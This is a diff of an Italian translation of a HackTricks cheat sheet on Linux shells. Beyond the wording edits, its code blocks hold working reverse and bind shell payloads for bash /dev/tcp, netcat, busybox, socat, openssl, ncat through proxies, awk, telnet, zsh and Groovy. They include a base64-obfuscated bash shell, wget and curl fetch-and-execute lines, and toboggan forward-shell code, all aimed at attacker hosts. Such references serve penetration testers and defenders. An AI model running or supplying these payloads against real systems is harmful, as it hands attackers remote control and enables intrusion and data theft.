@@ -1,14 +1,14 @@
-# Shell - Linux
+# <span class="translation-source-anchor" id="shells---linux"></span>Shell: Linux
 
 {{#include ../../banners/hacktricks-training.md}}
 
-**Se hai domande su una di queste shell, puoi verificarla su** [**https://explainshell.com/**](https://explainshell.com/).<sup>[[9]](#references)</sup>
+**In caso di domande su una di queste shell, puoi verificarle con** [**https://explainshell.com/**](https://explainshell.com/).<sup>[[9]](#references)</sup>
 
-## Full TTY
+## <span class="translation-source-anchor" id="full-tty"></span>TTY completo
 
-**Una volta ottenuta una reverse shell,**[ **leggi questa pagina per ottenere una Full TTY**](full-ttys.md)**.**
+**Una volta ottenuta una shell inversa**[ **leggi questa pagina per ottenere un TTY completo**](full-ttys.md).
 
-I payload di reverse shell di base raccolti di seguito sono documentati anche nei cheat sheet di HighOn.Coffee e PayloadsAllTheThings; verifica la disponibilità dell’interprete e delle utility sul target prima di sceglierne uno.<sup>[[1]](#references)[[4]](#references)</sup>
+Anche i payload di base per le shell inverse raccolti di seguito sono documentati nei cheat sheet di HighOn.Coffee e PayloadsAllTheThings; prima di sceglierne uno, verifica che l'interprete e le utilità siano disponibili sul sistema bersaglio.<sup>[[1]](#references)[[4]](#references)</sup>
 
 ## Bash | sh
 
@@ -27,7 +27,7 @@ exec >&0
 
 Non dimenticare di verificare anche con altre shell: sh, ash, bsh, csh, ksh, zsh, pdksh, tcsh e bash.
 
-### Shell sicura per i simboli
+### <span class="translation-source-anchor" id="symbol-safe-shell"></span>Shell sicura per i simboli
 
 ```bash
 #If you need a more stable connection do:
@@ -38,30 +38,30 @@ bash -c 'bash -i >& /dev/tcp/<ATTACKER-IP>/<PORT> 0>&1'
 echo bm9odXAgYmFzaCAtYyAnYmFzaCAtaSA+JiAvZGV2L3RjcC8xMC44LjQuMTg1LzQ0NDQgMD4mMScK | base64 -d | bash 2>/dev/null
 ```
 
-#### Spiegazione della shell
+#### <span class="translation-source-anchor" id="shell-explanation"></span>Spiegazione della shell
 
-I punti seguenti riassumono il comportamento documentato di Bash in modalità interattiva e per il reindirizzamento:<sup>[[10]](#references)[[11]](#references)</sup>
+I punti seguenti riassumono il comportamento documentato di Bash per le modalità interattiva e di reindirizzamento:<sup>[[10]](#references)[[11]](#references)</sup>
 
-1. **`bash -i`**: Questa parte del comando avvia una shell Bash interattiva (`-i`).
-2. **`>&`**: Questa parte del comando è una notazione abbreviata per **reindirizzare sia lo standard output** (`stdout`) sia **lo standard error** (`stderr`) verso la **stessa destinazione**.
-3. **`/dev/tcp/<ATTACKER-IP>/<PORT>`**: È un file speciale che **rappresenta una connessione TCP all'indirizzo IP e alla porta specificati**.
-   - **Reindirizzando i flussi di output ed errori verso questo file**, il comando invia di fatto l'output della sessione di shell interattiva alla macchina dell'attaccante.
-4. **`0>&1`**: Questa parte del comando **reindirizza lo standard input (`stdin`) verso la stessa destinazione dello standard output (`stdout`)**.
+1. **`bash -i`**: questa parte del comando avvia una shell Bash interattiva (`-i`).
+2. **`>&`**: questa parte del comando è una notazione abbreviata per **reindirizzare sia l'output standard** (`stdout`) sia **l'errore standard** (`stderr`) verso la **stessa destinazione**.
+3. **`/dev/tcp/<ATTACKER-IP>/<PORT>`**: si tratta di un file speciale che **rappresenta una connessione TCP all'indirizzo IP e alla porta specificati**.
+   - **Reindirizzando i flussi di output e di errore verso questo file**, il comando invia di fatto l'output della sessione shell interattiva alla macchina dell'attaccante.
+4. **`0>&1`**: questa parte del comando **reindirizza l'input standard (`stdin`) alla stessa destinazione dell'output standard (`stdout`)**.
 
-### Creare un file ed eseguirlo
+### <span class="translation-source-anchor" id="create-in-file-and-execute"></span>Creare nel file ed eseguire
 
 ```bash
 echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.sh; bash /tmp/sh.sh;
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## Forward Shell
+## <span class="translation-source-anchor" id="forward-shell"></span>Shell diretta
 
-Quando è disponibile una RCE ma una reverse shell è bloccata da un firewall, dal NAT o dal filtraggio del traffico in uscita, una forward shell tramite il canale RCE può fornire una sessione semi-interattiva.<sup>[[12]](#references)</sup>
+Quando è disponibile una RCE, ma una shell inversa è bloccata da un firewall, dal NAT o dal filtraggio del traffico in uscita, una shell diretta tramite il canale RCE può offrire una sessione semi-interattiva.<sup>[[12]](#references)</sup>
 
-Uno strumento consigliato a questo scopo è [toboggan](https://github.com/n3rada/toboggan.git), che avvolge una primitiva di esecuzione dei comandi in una sessione interattiva.<sup>[[12]](#references)</sup>
+Uno strumento consigliato a questo scopo è [toboggan](https://github.com/n3rada/toboggan.git), che racchiude una primitiva di esecuzione dei comandi in una sessione interattiva.<sup>[[12]](#references)</sup>
 
-Per usare toboggan, crea un modulo Python adatto al contesto RCE del sistema target; l'interfaccia del modulo prevede una funzione `execute(command, timeout)` che restituisce l'output dei comandi.<sup>[[12]](#references)</sup> Per esempio, un modulo chiamato `nix.py` potrebbe essere strutturato come segue:
+Per usare toboggan, crea un modulo Python adattato al contesto RCE del sistema bersaglio; l'interfaccia del modulo richiede una funzione `execute(command, timeout)` che restituisca l'output dei comandi.<sup>[[12]](#references)</sup> Ad esempio, un modulo chiamato `nix.py` potrebbe essere strutturato così:
 
 ```python3
 import jwt
@@ -87,23 +87,23 @@ def execute(command: str, timeout: float = None) -> str:
     return response.text
 ```
 
-Esegui il modulo usando la sintassi attuale della riga di comando di toboggan:<sup>[[12]](#references)</sup>
+Esegui il modulo con la sintassi attuale della riga di comando di toboggan:<sup>[[12]](#references)</sup>
 
 ```shell
 toboggan nix.py
 ```
 
-Questo avvia la sessione interattiva. Per il backend integrato di Burp Suite, usa `toboggan --request burp_request.xml`; per un backend con wrapper di comandi, usa `toboggan --exec-wrapper '<command_template>'`.<sup>[[12]](#references)</sup>
+In questo modo viene avviata la sessione interattiva. Per il backend integrato di Burp Suite, usa `toboggan --request burp_request.xml`; per un backend basato su un wrapper di comandi, usa `toboggan --exec-wrapper '<command_template>'`.<sup>[[12]](#references)</sup>
 
-Un’altra possibilità è l’implementazione forward-shell di `IppSec` [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
+Un'altra possibilità è l'implementazione di shell diretta di `IppSec` [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
 
 Devi modificare le seguenti parti:<sup>[[13]](#references)</sup>
 
 - L’URL dell’host vulnerabile
 - Il prefisso e il suffisso del payload (se presenti)
-- Il modo in cui viene inviato il payload (header? dati? informazioni aggiuntive?)
+- Il modo in cui viene inviato il payload (intestazioni? dati? informazioni aggiuntive?)
 
-Poi puoi **inviare comandi** o usare il **comando `upgrade`** per ottenere una PTY completa; l’implementazione controlla l’output a intervalli di circa 1,3 secondi.<sup>[[13]](#references)</sup>
+Quindi puoi **inviare comandi** oppure usare il **`upgrade` command** per ottenere una PTY completa; l’implementazione controlla l’output a intervalli di circa 1,3 secondi.<sup>[[13]](#references)</sup>
 
 ## Netcat
 
@@ -117,7 +117,7 @@ rm -f /tmp/bkpipe;mknod /tmp/bkpipe p;/bin/sh 0</tmp/bkpipe | nc <ATTACKER-IP> <
 
 ## BusyBox
 
-BusyBox combina molte utility in un unico eseguibile di piccole dimensioni ed è comune nei sistemi Linux piccoli o embedded. Se non è disponibile un `nc` autonomo, verifica se BusyBox lo include:<sup>[[8]](#references)[[19]](#references)</sup>
+BusyBox combina molte utilità in un unico eseguibile di piccole dimensioni ed è comune nei sistemi Linux piccoli o embedded. Se non è disponibile un `nc` autonomo, verifica se BusyBox lo mette a disposizione:<sup>[[8]](#references)[[19]](#references)</sup>
 
 ```bash
 busybox --list-full | grep -E '(^|/)nc$'
@@ -125,7 +125,7 @@ busybox nc <ATTACKER-IP> <PORT> -e /bin/sh
 busybox nc <ATTACKER-IP> <PORT> -e sh
 ```
 
-Se `busybox nc` è presente ma l'esecuzione interattiva è instabile, adatta il pattern FIFO della sezione `nc` a quell'applet:<sup>[[2]](#references)[[8]](#references)</sup>
+Se `busybox nc` è disponibile ma l’esecuzione interattiva è instabile, adatta lo schema FIFO della sezione `nc` a quell’applet:<sup>[[2]](#references)[[8]](#references)</sup>
 
 ```bash
 rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|busybox nc <ATTACKER-IP> <PORT> >/tmp/f
@@ -133,7 +133,7 @@ rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|busybox nc <ATTACKER-IP> <
 
 ## gsocket
 
-Consulta le istruzioni ufficiali per la distribuzione all'indirizzo [https://www.gsocket.io/deploy/](https://www.gsocket.io/deploy/).<sup>[[14]](#references)</sup>
+Consulta le istruzioni ufficiali per la distribuzione all’indirizzo [https://www.gsocket.io/deploy/](https://www.gsocket.io/deploy/).<sup>[[14]](#references)</sup>
 
 ```bash
 bash -c "$(curl -fsSL gsocket.io/x)"
@@ -156,7 +156,7 @@ rm -f /tmp/bkpipe;mknod /tmp/bkpipe p;/bin/sh 0</tmp/bkpipe | telnet <ATTACKER-I
 while true; do nc -l <port>; done
 ```
 
-Usa la stessa sequenza di input Enter/CTRL+D descritta nella sezione Whois.<sup>[[3]](#references)</sup>
+Usa la stessa sequenza di input Invio/CTRL+D descritta nella sezione Whois.<sup>[[3]](#references)</sup>
 
 **Vittima**
 
@@ -217,9 +217,9 @@ victim> ncat <ip> <port,eg.443> --ssl  -c  "bash -i 2>&1"
 attacker> ncat -l <port,eg.443> --ssl
 ```
 
-### Tramite un proxy outbound esplicito
+### <span class="translation-source-anchor" id="through-an-explicit-outbound-proxy"></span>Tramite un proxy in uscita esplicito
 
-Se il target può raggiungere un proxy HTTP `CONNECT` o SOCKS ma non può aprire una connessione TCP diretta al listener, usa **Ncat** in modalità connect. Il proxy deve consentire un tunnel verso l'host e la porta del listener; `CONNECT` inoltra i byte solo dopo la configurazione, quindi una shell semplice **non** è traffico HTTP né è cifrata solo perché usa un proxy HTTP.<sup>[[20]](#references)[[21]](#references)[[22]](#references)</sup>
+Se il target può raggiungere un proxy HTTP `CONNECT` o SOCKS, ma non può aprire una connessione TCP diretta verso il listener, usa **Ncat** in modalità di connessione. Il proxy deve consentire un tunnel verso l'host e la porta del listener; `CONNECT` inoltra i byte solo dopo la configurazione, quindi una shell semplice **non** è traffico HTTP né viene cifrata solo perché usa un proxy HTTP.<sup>[[20]](#references)[[21]](#references)[[22]](#references)</sup>
 
 ```bash
 # Attacker: expose a listener reachable from the proxy
@@ -232,7 +232,7 @@ ncat --proxy <PROXY_HOST>:<PROXY_PORT> --proxy-type http --exec "/bin/sh -i" <AT
 ncat --proxy <PROXY_HOST>:<PROXY_PORT> --proxy-type socks5 --exec "/bin/sh -i" <ATTACKER_HOST> 443
 ```
 
-Per un proxy autenticato, Ncat accetta `--proxy-auth` o `NCAT_PROXY_AUTH` (quest’ultimo evita di inserire le credenziali negli argomenti del comando).<sup>[[23]](#references)</sup> Per impostazione predefinita, i nomi host di destinazione vengono risolti dal proxy; usa `--proxy-dns local` solo quando è necessaria la risoluzione locale.<sup>[[23]](#references)</sup> Se il proxy impone TLS o protocolli applicativi oltre a `CONNECT`, usa un trasporto cifrato appropriato invece di presumere che la porta 443 mascheri una shell raw; consulta [tunneling and port forwarding](../tunneling-and-port-forwarding.md) per il trasporto basato su WebSocket.<sup>[[22]](#references)[[24]](#references)</sup>
+Per un proxy autenticato, Ncat accetta `--proxy-auth` oppure `NCAT_PROXY_AUTH` (la seconda opzione evita di inserire le credenziali negli argomenti del comando).<sup>[[23]](#references)</sup> Per impostazione predefinita, i nomi host di destinazione vengono risolti dal proxy; usa `--proxy-dns local` solo quando è necessaria la risoluzione locale.<sup>[[23]](#references)</sup> Se il proxy impone TLS o protocolli applicativi oltre a `CONNECT`, usa un trasporto cifrato adeguato, senza presumere che la porta 443 mascheri una shell non elaborata; consulta [tunneling e inoltro delle porte](../tunneling-and-port-forwarding.md) per il trasporto basato su WebSocket.<sup>[[22]](#references)[[24]](#references)</sup>
 
 ## Golang
 
@@ -294,7 +294,7 @@ or
 https://gitlab.com/0x4ndr3/blog/blob/master/JSgen/JSgen.py
 ```
 
-## Zsh (TCP integrato)
+## <span class="translation-source-anchor" id="zsh-built-in-tcp"></span>Zsh (TCP integrato)
 
 ```bash
 # Requires no external binaries; leverages zsh/net/tcp module
@@ -315,13 +315,13 @@ curl -L https://github.com/robiot/rustcat/releases/download/v3.0.0/rcat-v3.0.0-l
   && /tmp/rcat connect -s /bin/bash <ATTACKER-IP> 55600
 ```
 
-Funzionalità documentate dal progetto:<sup>[[5]](#references)</sup>
-- Cronologia dei comandi e completamento con tab nella modalità interattiva
-- `-s` per selezionare l'eseguibile della shell usato da `connect`
+Le funzionalità documentate dal progetto includono:<sup>[[5]](#references)</sup>
+- Cronologia dei comandi e completamento con il tasto Tab in modalità interattiva
+- `-s` per selezionare l'eseguibile della shell utilizzato da `connect`
 
 ## pwncat-cs
 
-Se hai già **una qualsiasi reverse shell raw** ma vuoi un listener in grado di configurare una sessione più utilizzabile, `pwncat-cs` può gestire la connessione e tentare di aprire una PTY remota.<sup>[[7]](#references)</sup>
+Se hai già **una qualsiasi shell inversa grezza** ma vuoi un listener in grado di predisporre una sessione più utilizzabile, `pwncat-cs` può gestire la connessione e tentare di creare una PTY remota.<sup>[[7]](#references)</sup>
 
 ```bash
 # Attacker - catch a plain reverse shell and auto-upgrade it when possible
@@ -332,11 +332,11 @@ pwncat-cs -lp 4444
 bash -c 'bash -i >& /dev/tcp/<ATTACKER-IP>/4444 0>&1'
 ```
 
-Supporta anche canali `ssl-bind` e `ssl-connect` **crittografati**, quindi puoi combinarlo con payload `ncat --ssl` o `socat OPENSSL:` quando hai bisogno della crittografia del trasporto.<sup>[[7]](#references)</sup>
+Supporta anche canali **cifrati** `ssl-bind` e `ssl-connect`, così puoi abbinarlo a payload `ncat --ssl` o `socat OPENSSL:` quando serve cifrare il trasporto.<sup>[[7]](#references)</sup>
 
-## revsh (crittografato e pivot-ready)
+## <span class="translation-source-anchor" id="revsh-encrypted--pivot-ready"></span>revsh (cifrato e pronto per il pivoting)
 
-`revsh` è un piccolo client/server C che fornisce una TTY completa tramite un **tunnel Diffie-Hellman crittografato** e può collegarsi facoltativamente a un'interfaccia **TUN/TAP** per il pivoting tramite VPN inversa.<sup>[[6]](#references)</sup>
+`revsh` è un client/server C minimale che fornisce un TTY completo tramite un **tunnel Diffie-Hellman cifrato** e può collegare facoltativamente un'interfaccia **TUN/TAP** per il pivoting inverso in stile VPN.<sup>[[6]](#references)</sup>
 
 ```bash
 # Build after preparing the OpenSSL dependency as described in the repository README
@@ -349,18 +349,18 @@ revsh -c 0.0.0.0:443
 ./revsh <ATTACKER-IP>:443
 ```
 
-Flag utili documentati da `revsh` includono:<sup>[[6]](#references)</sup>
-- `-b`: modalità bind-shell (abilitala su entrambe le estremità)
-- `-D [LHOST:]LPORT` o `-B [RHOST:]RPORT`: forwarding dinamico SOCKS 4/4a/5
-- `-x`: disabilita la configurazione automatica dei proxy, inclusa la configurazione predefinita di TUN/TAP
+Tra i flag utili documentati da `revsh` figurano:<sup>[[6]](#references)</sup>
+- `-b`: modalità bind shell (attivarla su entrambe le estremità)
+- `-D [LHOST:]LPORT` o `-B [RHOST:]RPORT`: inoltro dinamico SOCKS 4/4a/5
+- `-x`: disabilita la configurazione automatica dei proxy, inclusa quella predefinita di TUN/TAP
 
-Il tunnel crittografato evita di esporre il traffico della shell in testo in chiaro, ma da solo non aggira le policy di rete.<sup>[[6]](#references)</sup>
+Il tunnel cifrato evita di esporre il traffico della shell in chiaro, ma da solo non aggira le policy di rete.<sup>[[6]](#references)</sup>
 
 ## OpenSSL
 
-Questa sezione usa i comandi `req`, `s_server` e `s_client` di OpenSSL per creare un certificato e trasportare una shell su TLS.<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
+Questa sezione usa i comandi `req`, `s_server` e `s_client` di OpenSSL per creare un certificato e avviare una shell su TLS.<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
 
-L'attaccante (Kali)
+L’attaccante (Kali)
 
 ```bash
 openssl req -x509 -newkey rsa:4096 -keyout key.pem -out cert.pem -days 365 -nodes #Generate certificate
@@ -377,7 +377,7 @@ mkfifo /tmp/.s; /bin/sh -i </tmp/.s 2>&1 | openssl s_client -quiet -connect <ATT
 mkfifo /tmp/.s; /bin/sh -i </tmp/.s 2>&1 | openssl s_client -quiet -servername <DOMAIN> -verify_return_error -verify_hostname <DOMAIN> -connect <ATTACKER_IP>:<PORT> >/tmp/.s; rm /tmp/.s
 ```
 
-Puoi comunque usare il classico pattern a due listener quando vuoi canali di input/output separati.<sup>[[16]](#references)[[17]](#references)</sup>
+Puoi comunque usare il classico schema a **due listener** quando vuoi canali di input/output separati.<sup>[[16]](#references)[[17]](#references)</sup>
 
 ```bash
 #Linux
@@ -391,14 +391,14 @@ openssl.exe s_client -quiet -connect <ATTACKER_IP>:<PORT1>|cmd.exe|openssl s_cli
 
 [https://github.com/andrew-d/static-binaries](https://github.com/andrew-d/static-binaries)
 
-### Bind shell
+### <span class="translation-source-anchor" id="bind-shell"></span>Shell in ascolto
 
 ```bash
 victim> socat TCP-LISTEN:1337,reuseaddr,fork EXEC:bash,pty,stderr,setsid,sigint,sane
 attacker> socat FILE:`tty`,raw,echo=0 TCP:<victim_ip>:1337
 ```
 
-### Reverse shell
+### <span class="translation-source-anchor" id="reverse-shell"></span>Shell inversa
 
 ```bash
 attacker> socat TCP-LISTEN:1337,reuseaddr FILE:`tty`,raw,echo=0
@@ -419,7 +419,7 @@ awk 'BEGIN {s = "/inet/tcp/0/<IP>/<PORT>"; while(42) { do{ printf "shell>" |& s;
 while true; do nc -l 79; done
 ```
 
-Per inviare il comando, scrivilo, premi Invio e premi CTRL+D (per interrompere STDIN).<sup>[[3]](#references)</sup>
+Per inviare il comando, scrivilo, premi Invio e poi CTRL+D (per interrompere STDIN).<sup>[[3]](#references)</sup>
 
 **Vittima**
 
@@ -456,13 +456,13 @@ BEGIN {
 
 ## Xterm
 
-Questo tenterà di connettersi al tuo sistema sulla porta 6001.<sup>[[2]](#references)</sup>
+Tenterà di connettersi al tuo sistema sulla porta 6001.<sup>[[2]](#references)</sup>
 
 ```bash
 xterm -display 10.0.0.1:1
 ```
 
-Per ricevere la reverse shell, usa un server X in ascolto sulla porta 6001, come mostrato di seguito.<sup>[[2]](#references)</sup>
+Per intercettare la shell inversa, usa un server X in ascolto sulla porta 6001, come mostrato di seguito.<sup>[[2]](#references)</sup>
 
 ```bash
 # Authorize host
@@ -473,7 +473,7 @@ Xnest :1
 
 ## Groovy
 
-di [frohoff](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76). NOTA: la reverse shell Java funziona anche con Groovy.<sup>[[18]](#references)</sup>
+di [frohoff](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76). NOTA: la shell inversa Java funziona anche con Groovy.<sup>[[18]](#references)</sup>
 
 ```bash
 String host="localhost";
@@ -484,26 +484,26 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 
 ## <span class="translation-source-anchor" id="references"></span>Riferimenti
 
-- [1] [Cheat sheet per Reverse Shell: PHP, ASP, Netcat, Bash e Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
-- [2] [Cheat sheet per Reverse Shell](https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)
-- [3] [Uso di Whois e Finger per le Reverse Shell](https://tcm1911.github.io/posts/whois-and-finger-reverse-shell/)
-- [4] [PayloadsAllTheThings - Cheat sheet per Reverse Shell](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
-- [5] [rustcat - Il listener di porte moderno e reverse shell](https://github.com/robiot/rustcat)
-- [6] [revsh - Una reverse shell con supporto per terminale, tunneling dei dati e funzionalità avanzate di pivoting](https://github.com/emptymonkey/revsh)
-- [7] [pwncat (pwncat-cs) - Piattaforma di post-exploitation](https://github.com/calebstewart/pwncat)
+- [1] [Guida rapida alle shell inverse: PHP, ASP, Netcat, Bash e Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
+- [2] [Guida rapida alle shell inverse](https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)
+- [3] [Usare Whois e Finger per le shell inverse](https://tcm1911.github.io/posts/whois-and-finger-reverse-shell/)
+- [4] [PayloadsAllTheThings - Promemoria sulle shell inverse](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
+- [5] [rustcat - Il listener di porte moderno e la shell inversa](https://github.com/robiot/rustcat)
+- [6] [revsh - Una shell inversa con supporto per il terminale, tunneling dei dati e funzionalità avanzate di pivoting](https://github.com/emptymonkey/revsh)
+- [7] [pwncat (pwncat-cs) - piattaforma di post-sfruttamento](https://github.com/calebstewart/pwncat)
 - [8] [busybox | GTFOBins](https://gtfobins.org/gtfobins/busybox/)
 - [9] [explainshell.com](https://explainshell.com/)
-- [10] [Manuale di riferimento di Bash: Reindirizzamenti](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
-- [11] [Manuale di riferimento di Bash: Avvio di Bash](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
+- [10] [Manuale di riferimento di Bash: reindirizzamenti](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
+- [11] [Manuale di riferimento di Bash: avvio di Bash](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
 - [12] [toboggan](https://github.com/n3rada/toboggan)
 - [13] [forward-shell](https://github.com/IppSec/forward-shell)
-- [14] [Istruzioni per la distribuzione di Global Socket](https://www.gsocket.io/deploy/)
+- [14] [Istruzioni di distribuzione di Global Socket](https://www.gsocket.io/deploy/)
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
 - [17] [openssl-s_client](https://docs.openssl.org/master/man1/openssl-s_client/)
-- [18] [Reverse Shell pura in Groovy/Java](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76)
+- [18] [Reverse shell in puro Groovy/Java](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76)
 - [19] [BusyBox](https://busybox.net/about.html)
-- [20] [Uso di Ncat come proxy](https://nmap.org/ncat/guide/ncat-proxy.html)
+- [20] [Proxy con Ncat](https://nmap.org/ncat/guide/ncat-proxy.html)
 - [21] [Esecuzione di comandi con Ncat](https://nmap.org/ncat/guide/ncat-exec.html)
 - [22] [RFC 9110: CONNECT](https://www.rfc-editor.org/rfc/rfc9110.html#section-9.3.6)
 - [23] [Guida di riferimento di Ncat](https://nmap.org/book/ncat-man.html)
